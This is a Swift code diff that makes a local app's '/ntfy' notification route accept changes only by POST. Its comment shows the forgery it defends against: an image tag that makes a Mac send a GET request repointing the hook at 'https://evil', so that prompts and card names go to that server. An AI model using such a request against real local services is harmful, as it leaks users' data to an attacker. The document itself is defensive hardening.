@@ -47,6 +47,27 @@ public struct NtfyState: Codable, Sendable, Equatable {
     public init(ok: Bool, ntfy: NtfySetting? = nil) { self.ok = ok; self.ntfy = ntfy }
 }
 
+/// The `/ntfy` route's mutation rule, as a pure function so it is pinned by tests: what setting a
+/// request leaves behind, or nil when the request changes nothing.
+///
+/// Mutations are POST-only. The route used to apply `?topic=&server=&off=1` for any method, which
+/// made it GET-settable — and a GET is what a drive-by page can make the Mac issue
+/// (`<img src="http://mac:8080/ntfy?topic=…&server=https://evil">`), repointing the hook so the
+/// hub would then POST card names and prompts to that server. A GET (or any non-POST) only
+/// reports the current setting, which is what the route answers either way. The POST body's keys
+/// are merged into the query by the server (WebBodyParams — the body wins), so `query` here is
+/// already the merged params.
+public enum NtfyRoute {
+    public static func mutation(method: String, query: [String: String]) -> NtfySetting? {
+        guard method.uppercased() == "POST" else { return nil }
+        if query["off"] == "1" { return .init() }
+        if let topic = query["topic"] {
+            return NtfySetting(topic: topic.isEmpty ? nil : topic, server: query["server"])
+        }
+        return nil
+    }
+}
+
 public enum NtfyError: Error, Sendable, Equatable {
     /// The setting is off — no request is built.
     case disabled
